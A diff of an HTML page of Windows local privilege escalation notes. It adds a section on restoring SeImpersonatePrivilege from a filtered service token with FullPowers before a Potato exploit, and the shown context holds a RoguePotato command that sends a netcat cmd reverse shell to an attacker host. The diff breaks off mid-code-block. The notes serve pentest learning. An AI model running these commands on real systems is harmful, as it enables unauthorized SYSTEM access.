@@ -32,7 +32,7 @@
 <a class="lang" href="../Windows-Local-PrivEsc.html" lang="ar" hreflang="ar">العربية</a>
 </header>
 <div class="layout">
-<nav id="nav" aria-label="Notes and sections"><ol class="path"><li class="band b1"><span class="held">You have a normal user</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li class="cur"><a class="stop" href="Windows-Local-PrivEsc.html" aria-current="page" dir="ltr">Windows Local PrivEsc</a><ol class="toc"><li><a href="#Windows-Local-PrivEsc-s2">0. Methodology</a><ol><li><a href="#Windows-Local-PrivEsc-s3">Quick theory you need to understand</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s7">1. Basic Enumeration</a><ol><li><a href="#Windows-Local-PrivEsc-s8">System</a></li><li><a href="#Windows-Local-PrivEsc-s9">Current user</a></li><li><a href="#Windows-Local-PrivEsc-s10">Environment and executables</a></li><li><a href="#Windows-Local-PrivEsc-s11">Network</a></li><li><a href="#Windows-Local-PrivEsc-s12">Protection</a></li><li><a href="#Windows-Local-PrivEsc-s13">Credential protection and logging settings</a></li><li><a href="#Windows-Local-PrivEsc-s14">Drives and proxy</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s15">2. Users, Groups &amp; Permissions</a><ol><li><a href="#Windows-Local-PrivEsc-s16">Privileged groups</a></li><li><a href="#Windows-Local-PrivEsc-s17">File permissions (icacls)</a></li><li><a href="#Windows-Local-PrivEsc-s18">accesschk (Sysinternals)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s19">3. Hunting for Credentials (stored passwords)</a><ol><li><a href="#Windows-Local-PrivEsc-s20">Searching files</a></li><li><a href="#Windows-Local-PrivEsc-s21">PowerShell history and transcripts</a></li><li><a href="#Windows-Local-PrivEsc-s22">Installation files (Unattend / Sysprep)</a></li><li><a href="#Windows-Local-PrivEsc-s23">Registry</a></li><li><a href="#Windows-Local-PrivEsc-s24">Wi-Fi</a></li><li><a href="#Windows-Local-PrivEsc-s25">IIS / Web Configs</a></li><li><a href="#Windows-Local-PrivEsc-s26">Saved PowerShell Credentials (Export-Clixml)</a></li><li><a href="#Windows-Local-PrivEsc-s27">RDP</a></li><li><a href="#Windows-Local-PrivEsc-s28">Recently run commands (RunMRU)</a></li><li><a href="#Windows-Local-PrivEsc-s29">Sticky Notes</a></li><li><a href="#Windows-Local-PrivEsc-s30">SAM &amp; SYSTEM Backups</a></li><li><a href="#Windows-Local-PrivEsc-s31">GPP Passwords (Group Policy Preferences)</a></li><li><a href="#Windows-Local-PrivEsc-s32">Cloud Credentials</a></li><li><a href="#Windows-Local-PrivEsc-s33">SSH Keys</a></li><li><a href="#Windows-Local-PrivEsc-s34">OpenVPN / Wi-Fi / Browsers</a></li><li><a href="#Windows-Local-PrivEsc-s35">Recycle Bin</a></li><li><a href="#Windows-Local-PrivEsc-s36">Alternate Data Streams (ADS)</a></li><li><a href="#Windows-Local-PrivEsc-s37">Leaked credentials in Git repos</a></li><li><a href="#Windows-Local-PrivEsc-s38">Hardcoded Credentials (Decompiling)</a></li><li><a href="#Windows-Local-PrivEsc-s39">Credentials in process memory</a></li><li><a href="#Windows-Local-PrivEsc-s40">Monitoring command lines</a></li><li><a href="#Windows-Local-PrivEsc-s41">SCCM Network Access Account</a></li><li><a href="#Windows-Local-PrivEsc-s42">Tools that look for passwords automatically</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s43">4. Credential Manager &amp; Windows Vault</a></li><li><a href="#Windows-Local-PrivEsc-s44">5. DPAPI (Data Protection API)</a><ol><li><a href="#Windows-Local-PrivEsc-s45">The idea</a></li><li><a href="#Windows-Local-PrivEsc-s46">File locations</a></li><li><a href="#Windows-Local-PrivEsc-s47">Ways to extract the Master Keys</a></li><li><a href="#Windows-Local-PrivEsc-s48">Finding DPAPI blobs anywhere</a></li><li><a href="#Windows-Local-PrivEsc-s49">SharpDPAPI – from the user's context vs from another context</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s50">Browser Credentials Extraction</a><ol><li><a href="#Windows-Local-PrivEsc-s51">File locations</a></li><li><a href="#Windows-Local-PrivEsc-s52">How Chrome encrypts (Chromium)</a></li><li><a href="#Windows-Local-PrivEsc-s53">SharpChrome (part of SharpDPAPI)</a></li><li><a href="#Windows-Local-PrivEsc-s54">HackBrowserData</a></li><li><a href="#Windows-Local-PrivEsc-s55">LaZagne</a></li><li><a href="#Windows-Local-PrivEsc-s56">App-Bound Encryption (v20)</a></li><li><a href="#Windows-Local-PrivEsc-s58">Firefox</a></li><li><a href="#Windows-Local-PrivEsc-s59">By hand: reading the SQLite files</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s60">6. Token Privileges Abuse</a><ol><li><a href="#Windows-Local-PrivEsc-s61">The idea</a></li><li><a href="#Windows-Local-PrivEsc-s62">SeImpersonatePrivilege – Potatoes</a></li><li><a href="#Windows-Local-PrivEsc-s69">SeBackupPrivilege</a></li><li><a href="#Windows-Local-PrivEsc-s71">SeRestorePrivilege / SeTakeOwnershipPrivilege</a></li><li><a href="#Windows-Local-PrivEsc-s72">SeDebugPrivilege</a></li><li><a href="#Windows-Local-PrivEsc-s73">SeManageVolumePrivilege</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s74">7. Services Exploitation</a><ol><li><a href="#Windows-Local-PrivEsc-s75">Enumeration</a></li><li><a href="#Windows-Local-PrivEsc-s76">Understanding service SDDL</a></li><li><a href="#Windows-Local-PrivEsc-s77">7.1 Weak Service Permissions (changing the binPath)</a></li><li><a href="#Windows-Local-PrivEsc-s78">7.2 Weak Service Binary Permissions</a></li><li><a href="#Windows-Local-PrivEsc-s79">7.3 Unquoted Service Path</a></li><li><a href="#Windows-Local-PrivEsc-s80">7.4 Weak Service Registry Permissions</a></li><li><a href="#Windows-Local-PrivEsc-s81">7.5 Registry AppendData / CreateSubKey (Perfusion)</a></li><li><a href="#Windows-Local-PrivEsc-s82">7.6 Recovery Actions</a></li><li><a href="#Windows-Local-PrivEsc-s83">7.7 A disabled service</a></li><li><a href="#Windows-Local-PrivEsc-s84">Managing services</a></li><li><a href="#Windows-Local-PrivEsc-s85">DLLs loaded by a service</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s86">8. Programs &amp; Processes</a><ol><li><a href="#Windows-Local-PrivEsc-s87">Writable program folders</a></li><li><a href="#Windows-Local-PrivEsc-s88">GUI programs running as SYSTEM (Insecure GUI Apps)</a></li><li><a href="#Windows-Local-PrivEsc-s89">Drivers</a></li><li><a href="#Windows-Local-PrivEsc-s90">Windows Subsystem for Linux (WSL)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s91">9. DLL Hijacking</a><ol><li><a href="#Windows-Local-PrivEsc-s92">The idea</a></li><li><a href="#Windows-Local-PrivEsc-s93">Search order (SafeDllSearchMode enabled – the default)</a></li><li><a href="#Windows-Local-PrivEsc-s94">How do you find a missing DLL? (Process Monitor)</a></li><li><a href="#Windows-Local-PrivEsc-s95">Writing the DLL</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s96">10. Registry Abuse</a><ol><li><a href="#Windows-Local-PrivEsc-s97">10.1 AlwaysInstallElevated</a></li><li><a href="#Windows-Local-PrivEsc-s98">10.2 Service ImagePath</a></li><li><a href="#Windows-Local-PrivEsc-s99">10.3 AppInit_DLLs</a></li><li><a href="#Windows-Local-PrivEsc-s100">10.4 Run / RunOnce</a></li><li><a href="#Windows-Local-PrivEsc-s101">10.4.1 Startup Folder</a></li><li><a href="#Windows-Local-PrivEsc-s102">10.4.2 Autoruns (every automatic start location)</a></li><li><a href="#Windows-Local-PrivEsc-s103">10.4.3 COM Hijacking / COM DLL Overwriting</a></li><li><a href="#Windows-Local-PrivEsc-s104">10.5 Winlogon (Shell / Userinit)</a></li><li><a href="#Windows-Local-PrivEsc-s105">10.6 Registry hives (for reference)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s106">11. Scheduled Tasks</a></li><li><a href="#Windows-Local-PrivEsc-s107">12. UAC Bypass</a><ol><li><a href="#Windows-Local-PrivEsc-s108">The idea</a></li><li><a href="#Windows-Local-PrivEsc-s109">Level 0 – no prompt</a></li><li><a href="#Windows-Local-PrivEsc-s110">Level 5 (the default) – fodhelper</a></li><li><a href="#Windows-Local-PrivEsc-s111">Levels 1-4</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s112">13. Windows Hashes</a><ol><li><a href="#Windows-Local-PrivEsc-s113">Hash types</a></li><li><a href="#Windows-Local-PrivEsc-s114">How they are calculated</a></li><li><a href="#Windows-Local-PrivEsc-s115">Dumping hashes</a></li><li><a href="#Windows-Local-PrivEsc-s116">Stealing Net-NTLM with Responder</a></li><li><a href="#Windows-Local-PrivEsc-s117">Cracking</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s118">14. Leaked Handles</a><ol><li><a href="#Windows-Local-PrivEsc-s119">The idea</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s120">15. Missing Patches &amp; Kernel Exploits</a><ol><li><a href="#Windows-Local-PrivEsc-s121">WES-NG</a></li><li><a href="#Windows-Local-PrivEsc-s122">HiveNightmare / SeriousSAM (CVE-2021-36934)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s123">16. GPO Abuse (Local Admin through a GPO)</a></li><li><a href="#Windows-Local-PrivEsc-s124">Feature Abuse – Jenkins (Enterprise Applications)</a></li><li><a href="#Windows-Local-PrivEsc-s125">WSUS over HTTP</a></li><li><a href="#Windows-Local-PrivEsc-s126">KrbRelayUp (Domain-joined)</a></li><li><a href="#Windows-Local-PrivEsc-s127">Named Pipe Client Impersonation</a></li><li><a href="#Windows-Local-PrivEsc-s128">CVE-2019-1388 (Certificate Dialog)</a></li><li><a href="#Windows-Local-PrivEsc-s129">Arbitrary File Delete / Move → SYSTEM</a></li><li><a href="#Windows-Local-PrivEsc-s130">ShieldBreak – exploiting Microsoft Defender itself (2026)</a><ol><li><a href="#Windows-Local-PrivEsc-s131">The basic idea</a></li><li><a href="#Windows-Local-PrivEsc-s132">The exploitation chain</a></li><li><a href="#Windows-Local-PrivEsc-s133">The techniques it combines (each one is worth understanding on its own)</a></li><li><a href="#Windows-Local-PrivEsc-s139">The family: other Defender and Windows vulnerabilities from the same researcher (2026)</a></li><li><a href="#Windows-Local-PrivEsc-s140">Enumeration and detection (for defense and the lab)</a></li><li><a href="#Windows-Local-PrivEsc-s141">Protection (until the patch is applied)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s142">From Admin / High to SYSTEM</a><ol><li><a href="#Windows-Local-PrivEsc-s143">From LOCAL SERVICE / NETWORK SERVICE to Full Privileges</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s144">17. File Transfer</a></li><li><a href="#Windows-Local-PrivEsc-s145">18. Reverse Shells</a><ol><li><a href="#Windows-Local-PrivEsc-s146">Netcat</a></li><li><a href="#Windows-Local-PrivEsc-s147">Invoke-PowerShellTcp (Nishang)</a></li><li><a href="#Windows-Local-PrivEsc-s148">msfvenom</a></li><li><a href="#Windows-Local-PrivEsc-s149">PowerShell Base64 One-liner (Python generator)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s150">19. Cross Compilation</a></li><li><a href="#Windows-Local-PrivEsc-s151">20. Enumeration Scripts</a><ol><li><a href="#Windows-Local-PrivEsc-s152">winPEAS</a></li><li><a href="#Windows-Local-PrivEsc-s153">PrivescCheck</a></li><li><a href="#Windows-Local-PrivEsc-s154">PowerUp</a></li><li><a href="#Windows-Local-PrivEsc-s155">SharpUp / Seatbelt</a></li><li><a href="#Windows-Local-PrivEsc-s156">BeRoot</a></li><li><a href="#Windows-Local-PrivEsc-s157">Privesc (enjoiz)</a></li><li><a href="#Windows-Local-PrivEsc-s158">PrivKit (Cobalt Strike BOF)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s159">Mitigation (protection against each technique)</a></li><li><a href="#Windows-Local-PrivEsc-s160">21. AMSI (for reference)</a></li><li><a href="#Windows-Local-PrivEsc-s161">References</a></li></ol></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">You are admin on a machine</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">You are Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">At any stage</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
+<nav id="nav" aria-label="Notes and sections"><ol class="path"><li class="band b1"><span class="held">You have a normal user</span><ol><li><a class="stop" href="AD-Enumeration-Cheatsheet.html" dir="ltr">Enumeration</a></li><li class="cur"><a class="stop" href="Windows-Local-PrivEsc.html" aria-current="page" dir="ltr">Windows Local PrivEsc</a><ol class="toc"><li><a href="#Windows-Local-PrivEsc-s2">0. Methodology</a><ol><li><a href="#Windows-Local-PrivEsc-s3">Quick theory you need to understand</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s7">1. Basic Enumeration</a><ol><li><a href="#Windows-Local-PrivEsc-s8">System</a></li><li><a href="#Windows-Local-PrivEsc-s9">Current user</a></li><li><a href="#Windows-Local-PrivEsc-s10">Environment and executables</a></li><li><a href="#Windows-Local-PrivEsc-s11">Network</a></li><li><a href="#Windows-Local-PrivEsc-s12">Protection</a></li><li><a href="#Windows-Local-PrivEsc-s13">Credential protection and logging settings</a></li><li><a href="#Windows-Local-PrivEsc-s14">Drives and proxy</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s15">2. Users, Groups &amp; Permissions</a><ol><li><a href="#Windows-Local-PrivEsc-s16">Privileged groups</a></li><li><a href="#Windows-Local-PrivEsc-s17">File permissions (icacls)</a></li><li><a href="#Windows-Local-PrivEsc-s18">accesschk (Sysinternals)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s19">3. Hunting for Credentials (stored passwords)</a><ol><li><a href="#Windows-Local-PrivEsc-s20">Searching files</a></li><li><a href="#Windows-Local-PrivEsc-s21">PowerShell history and transcripts</a></li><li><a href="#Windows-Local-PrivEsc-s22">Installation files (Unattend / Sysprep)</a></li><li><a href="#Windows-Local-PrivEsc-s23">Registry</a></li><li><a href="#Windows-Local-PrivEsc-s24">Wi-Fi</a></li><li><a href="#Windows-Local-PrivEsc-s25">IIS / Web Configs</a></li><li><a href="#Windows-Local-PrivEsc-s26">Saved PowerShell Credentials (Export-Clixml)</a></li><li><a href="#Windows-Local-PrivEsc-s27">RDP</a></li><li><a href="#Windows-Local-PrivEsc-s28">Recently run commands (RunMRU)</a></li><li><a href="#Windows-Local-PrivEsc-s29">Sticky Notes</a></li><li><a href="#Windows-Local-PrivEsc-s30">SAM &amp; SYSTEM Backups</a></li><li><a href="#Windows-Local-PrivEsc-s31">GPP Passwords (Group Policy Preferences)</a></li><li><a href="#Windows-Local-PrivEsc-s32">Cloud Credentials</a></li><li><a href="#Windows-Local-PrivEsc-s33">SSH Keys</a></li><li><a href="#Windows-Local-PrivEsc-s34">OpenVPN / Wi-Fi / Browsers</a></li><li><a href="#Windows-Local-PrivEsc-s35">Recycle Bin</a></li><li><a href="#Windows-Local-PrivEsc-s36">Alternate Data Streams (ADS)</a></li><li><a href="#Windows-Local-PrivEsc-s37">Leaked credentials in Git repos</a></li><li><a href="#Windows-Local-PrivEsc-s38">Hardcoded Credentials (Decompiling)</a></li><li><a href="#Windows-Local-PrivEsc-s39">Credentials in process memory</a></li><li><a href="#Windows-Local-PrivEsc-s40">Monitoring command lines</a></li><li><a href="#Windows-Local-PrivEsc-s41">SCCM Network Access Account</a></li><li><a href="#Windows-Local-PrivEsc-s42">Tools that look for passwords automatically</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s43">4. Credential Manager &amp; Windows Vault</a></li><li><a href="#Windows-Local-PrivEsc-s44">5. DPAPI (Data Protection API)</a><ol><li><a href="#Windows-Local-PrivEsc-s45">The idea</a></li><li><a href="#Windows-Local-PrivEsc-s46">File locations</a></li><li><a href="#Windows-Local-PrivEsc-s47">Ways to extract the Master Keys</a></li><li><a href="#Windows-Local-PrivEsc-s48">Finding DPAPI blobs anywhere</a></li><li><a href="#Windows-Local-PrivEsc-s49">SharpDPAPI – from the user's context vs from another context</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s50">Browser Credentials Extraction</a><ol><li><a href="#Windows-Local-PrivEsc-s51">File locations</a></li><li><a href="#Windows-Local-PrivEsc-s52">How Chrome encrypts (Chromium)</a></li><li><a href="#Windows-Local-PrivEsc-s53">SharpChrome (part of SharpDPAPI)</a></li><li><a href="#Windows-Local-PrivEsc-s54">HackBrowserData</a></li><li><a href="#Windows-Local-PrivEsc-s55">LaZagne</a></li><li><a href="#Windows-Local-PrivEsc-s56">App-Bound Encryption (v20)</a></li><li><a href="#Windows-Local-PrivEsc-s58">Firefox</a></li><li><a href="#Windows-Local-PrivEsc-s59">By hand: reading the SQLite files</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s60">6. Token Privileges Abuse</a><ol><li><a href="#Windows-Local-PrivEsc-s61">The idea</a></li><li><a href="#Windows-Local-PrivEsc-s62">SeImpersonatePrivilege – Potatoes</a></li><li><a href="#Windows-Local-PrivEsc-s69">Scenario: SeImpersonate is missing (Restricted Token) → FullPowers → Potato</a></li><li><a href="#Windows-Local-PrivEsc-s70">SeBackupPrivilege</a></li><li><a href="#Windows-Local-PrivEsc-s72">SeRestorePrivilege / SeTakeOwnershipPrivilege</a></li><li><a href="#Windows-Local-PrivEsc-s73">SeDebugPrivilege</a></li><li><a href="#Windows-Local-PrivEsc-s74">SeManageVolumePrivilege</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s75">7. Services Exploitation</a><ol><li><a href="#Windows-Local-PrivEsc-s76">Enumeration</a></li><li><a href="#Windows-Local-PrivEsc-s77">Understanding service SDDL</a></li><li><a href="#Windows-Local-PrivEsc-s78">7.1 Weak Service Permissions (changing the binPath)</a></li><li><a href="#Windows-Local-PrivEsc-s79">7.2 Weak Service Binary Permissions</a></li><li><a href="#Windows-Local-PrivEsc-s80">7.3 Unquoted Service Path</a></li><li><a href="#Windows-Local-PrivEsc-s81">7.4 Weak Service Registry Permissions</a></li><li><a href="#Windows-Local-PrivEsc-s82">7.5 Registry AppendData / CreateSubKey (Perfusion)</a></li><li><a href="#Windows-Local-PrivEsc-s83">7.6 Recovery Actions</a></li><li><a href="#Windows-Local-PrivEsc-s84">7.7 A disabled service</a></li><li><a href="#Windows-Local-PrivEsc-s85">Managing services</a></li><li><a href="#Windows-Local-PrivEsc-s86">DLLs loaded by a service</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s87">8. Programs &amp; Processes</a><ol><li><a href="#Windows-Local-PrivEsc-s88">Writable program folders</a></li><li><a href="#Windows-Local-PrivEsc-s89">GUI programs running as SYSTEM (Insecure GUI Apps)</a></li><li><a href="#Windows-Local-PrivEsc-s90">Drivers</a></li><li><a href="#Windows-Local-PrivEsc-s91">Windows Subsystem for Linux (WSL)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s92">9. DLL Hijacking</a><ol><li><a href="#Windows-Local-PrivEsc-s93">The idea</a></li><li><a href="#Windows-Local-PrivEsc-s94">Search order (SafeDllSearchMode enabled – the default)</a></li><li><a href="#Windows-Local-PrivEsc-s95">How do you find a missing DLL? (Process Monitor)</a></li><li><a href="#Windows-Local-PrivEsc-s96">Writing the DLL</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s97">10. Registry Abuse</a><ol><li><a href="#Windows-Local-PrivEsc-s98">10.1 AlwaysInstallElevated</a></li><li><a href="#Windows-Local-PrivEsc-s99">10.2 Service ImagePath</a></li><li><a href="#Windows-Local-PrivEsc-s100">10.3 AppInit_DLLs</a></li><li><a href="#Windows-Local-PrivEsc-s101">10.4 Run / RunOnce</a></li><li><a href="#Windows-Local-PrivEsc-s102">10.4.1 Startup Folder</a></li><li><a href="#Windows-Local-PrivEsc-s103">10.4.2 Autoruns (every automatic start location)</a></li><li><a href="#Windows-Local-PrivEsc-s104">10.4.3 COM Hijacking / COM DLL Overwriting</a></li><li><a href="#Windows-Local-PrivEsc-s105">10.5 Winlogon (Shell / Userinit)</a></li><li><a href="#Windows-Local-PrivEsc-s106">10.6 Registry hives (for reference)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s107">11. Scheduled Tasks</a></li><li><a href="#Windows-Local-PrivEsc-s108">12. UAC Bypass</a><ol><li><a href="#Windows-Local-PrivEsc-s109">The idea</a></li><li><a href="#Windows-Local-PrivEsc-s110">Level 0 – no prompt</a></li><li><a href="#Windows-Local-PrivEsc-s111">Level 5 (the default) – fodhelper</a></li><li><a href="#Windows-Local-PrivEsc-s112">Levels 1-4</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s113">13. Windows Hashes</a><ol><li><a href="#Windows-Local-PrivEsc-s114">Hash types</a></li><li><a href="#Windows-Local-PrivEsc-s115">How they are calculated</a></li><li><a href="#Windows-Local-PrivEsc-s116">Dumping hashes</a></li><li><a href="#Windows-Local-PrivEsc-s117">Stealing Net-NTLM with Responder</a></li><li><a href="#Windows-Local-PrivEsc-s118">Cracking</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s119">14. Leaked Handles</a><ol><li><a href="#Windows-Local-PrivEsc-s120">The idea</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s121">15. Missing Patches &amp; Kernel Exploits</a><ol><li><a href="#Windows-Local-PrivEsc-s122">WES-NG</a></li><li><a href="#Windows-Local-PrivEsc-s123">HiveNightmare / SeriousSAM (CVE-2021-36934)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s124">16. GPO Abuse (Local Admin through a GPO)</a></li><li><a href="#Windows-Local-PrivEsc-s125">Feature Abuse – Jenkins (Enterprise Applications)</a></li><li><a href="#Windows-Local-PrivEsc-s126">WSUS over HTTP</a></li><li><a href="#Windows-Local-PrivEsc-s127">KrbRelayUp (Domain-joined)</a></li><li><a href="#Windows-Local-PrivEsc-s128">Named Pipe Client Impersonation</a></li><li><a href="#Windows-Local-PrivEsc-s129">CVE-2019-1388 (Certificate Dialog)</a></li><li><a href="#Windows-Local-PrivEsc-s130">Arbitrary File Delete / Move → SYSTEM</a></li><li><a href="#Windows-Local-PrivEsc-s131">ShieldBreak – exploiting Microsoft Defender itself (2026)</a><ol><li><a href="#Windows-Local-PrivEsc-s132">The basic idea</a></li><li><a href="#Windows-Local-PrivEsc-s133">The exploitation chain</a></li><li><a href="#Windows-Local-PrivEsc-s134">The techniques it combines (each one is worth understanding on its own)</a></li><li><a href="#Windows-Local-PrivEsc-s140">The family: other Defender and Windows vulnerabilities from the same researcher (2026)</a></li><li><a href="#Windows-Local-PrivEsc-s141">Enumeration and detection (for defense and the lab)</a></li><li><a href="#Windows-Local-PrivEsc-s142">Protection (until the patch is applied)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s143">From Admin / High to SYSTEM</a><ol><li><a href="#Windows-Local-PrivEsc-s144">From LOCAL SERVICE / NETWORK SERVICE to Full Privileges</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s145">17. File Transfer</a></li><li><a href="#Windows-Local-PrivEsc-s146">18. Reverse Shells</a><ol><li><a href="#Windows-Local-PrivEsc-s147">Netcat</a></li><li><a href="#Windows-Local-PrivEsc-s148">Invoke-PowerShellTcp (Nishang)</a></li><li><a href="#Windows-Local-PrivEsc-s149">msfvenom</a></li><li><a href="#Windows-Local-PrivEsc-s150">PowerShell Base64 One-liner (Python generator)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s151">19. Cross Compilation</a></li><li><a href="#Windows-Local-PrivEsc-s152">20. Enumeration Scripts</a><ol><li><a href="#Windows-Local-PrivEsc-s153">winPEAS</a></li><li><a href="#Windows-Local-PrivEsc-s154">PrivescCheck</a></li><li><a href="#Windows-Local-PrivEsc-s155">PowerUp</a></li><li><a href="#Windows-Local-PrivEsc-s156">SharpUp / Seatbelt</a></li><li><a href="#Windows-Local-PrivEsc-s157">BeRoot</a></li><li><a href="#Windows-Local-PrivEsc-s158">Privesc (enjoiz)</a></li><li><a href="#Windows-Local-PrivEsc-s159">PrivKit (Cobalt Strike BOF)</a></li></ol></li><li><a href="#Windows-Local-PrivEsc-s160">Mitigation (protection against each technique)</a></li><li><a href="#Windows-Local-PrivEsc-s161">21. AMSI (for reference)</a></li><li><a href="#Windows-Local-PrivEsc-s162">References</a></li></ol></li><li><a class="stop" href="AD-Privilege-Escalation.html" dir="ltr">AD Privilege Escalation</a></li></ol></li><li class="band b2"><span class="held">You are admin on a machine</span><ol><li><a class="stop" href="AD-Lateral-Movement.html" dir="ltr">Lateral Movement</a></li><li><a class="stop" href="AD-Credential-Dumping.html" dir="ltr">Credential Dumping</a></li><li><a class="stop" href="AD-Kerberos-Delegation.html" dir="ltr">Kerberos Delegation</a></li></ol></li><li class="band b3"><span class="held">You are Domain Admin</span><ol><li><a class="stop" href="AD-Domain-Persistence.html" dir="ltr">Domain Persistence</a></li><li><a class="stop" href="AD-Trusts-Cross-Forest.html" dir="ltr">Trusts and Cross-Forest</a></li></ol></li><li class="band b0"><span class="held">At any stage</span><ol><li><a class="stop" href="AD-Operational-Tips.html" dir="ltr">Operational Tips</a></li></ol></li></ol></nav>
 <main id="main" tabindex="-1"><article class="prose">
 <h1 id="Windows-Local-PrivEsc-s1">Windows Local Privilege Escalation – Notes</h1>
 <p class="need b1"><span>Where you start:</span> You have a normal user</p>
@@ -777,7 +777,62 @@ sudo socat tcp-listen:135,reuseaddr,fork tcp:&lt;VICTIM_IP&gt;:9999</code></pre>
 <div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">on the victim</bdi></span>
 .\RoguePotato.exe -r &lt;ATTACKER_IP&gt; -e &quot;C:\Users\Public\nc64.exe &lt;ATTACKER_IP&gt; &lt;PORT&gt; -e cmd&quot; -l 9999</code></pre></div>
 <p class="k k-note"><strong>Explanation:</strong> Modern Windows does not allow OXID resolution on a port other than 135, so you run a redirector on your machine (port 135) that sends the request back to the victim on a port you choose.</p>
-<h3 id="Windows-Local-PrivEsc-s69">SeBackupPrivilege <a class="anchor" href="#Windows-Local-PrivEsc-s69" aria-label="Link to this section">#</a></h3>
+<h3 id="Windows-Local-PrivEsc-s69">Scenario: SeImpersonate is missing (Restricted Token) → FullPowers → Potato <a class="anchor" href="#Windows-Local-PrivEsc-s69" aria-label="Link to this section">#</a></h3>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/itm4n/FullPowers"><svg aria-hidden="true"><use href="#i-git"/></svg>itm4n/FullPowers</a></p>
+<p class="k k-note"><strong>The situation:</strong> You got a shell as <code>LOCAL SERVICE</code> or <code>NETWORK SERVICE</code> and expect SeImpersonatePrivilege so you can run a Potato, but <code>whoami /priv</code> shows only one or two privileges. The account itself is entitled to the privilege, but the service is configured to run with a <strong>filtered token</strong> (fewer privileges than the default), and your shell inherited that token.</p>
+<figure class="diagram" dir="ltr"><pre class="mermaid" dir="ltr">flowchart TD
+    A[Shell as LOCAL SERVICE&lt;br/&gt;or NETWORK SERVICE] --&gt; B{SeImpersonate listed&lt;br/&gt;in whoami /priv?}
+    B -- Yes --&gt; P[Potato&lt;br/&gt;GodPotato / PrintSpoofer]
+    B -- No: filtered token --&gt; F[FullPowers or a scheduled task&lt;br/&gt;as the same account]
+    F --&gt; N[New process with the default privileges&lt;br/&gt;including SeImpersonate]
+    N --&gt; P
+    P --&gt; S[NT AUTHORITY\SYSTEM]</pre></figure>
+<p class="k k-note"><strong>Why the Task Scheduler gives them back:</strong> Any account can create a scheduled task for itself. The task&#39;s process is started by the Task Scheduler service, not by the filtered service, so it gets the account&#39;s default privileges. The exception is <strong>SeImpersonate</strong>: it only comes back if the task asks for it by name in <code>RequiredPrivileges</code>.</p>
+<h5>1) Make sure this is your case</h5>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>whoami                   <span class="c"> # <bdi dir="ltr">local service or network service</bdi></span>
+whoami /priv             <span class="c"> # <bdi dir="ltr">SeImpersonatePrivilege is not in the list at all</bdi></span>
+
+<span class="c"># <bdi dir="ltr">get the service name from the process PID, then see which privileges it is allowed</bdi></span>
+tasklist /svc /fi &quot;PID eq &lt;PID&gt;&quot;
+sc.exe qprivs &lt;SERVICE_NAME&gt;</code></pre></div>
+<p>An example of a filtered token:</p>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code>Privilege Name          Description              State
+======================= ======================== =======
+SeChangeNotifyPrivilege Bypass traverse checking Enabled
+SeCreateGlobalPrivilege Create global objects    Enabled</code></pre></div>
+<p class="k k-note"><strong>Note:</strong> <strong>Disabled</strong> and <strong>missing</strong> are different things. If SeImpersonate is listed as <code>Disabled</code>, you have it, so run the Potato directly. This scenario is for when the line is not there at all.</p>
+<h5>2) Get the privileges back with FullPowers</h5>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="en">Copy</button><pre tabindex="0"><code><span class="c"># <bdi dir="ltr">an interactive shell in the same console</bdi></span>
+.\FullPowers.exe
+
+<span class="c"># <bdi dir="ltr">if you are in a reverse shell: open a new one and exit</bdi></span>
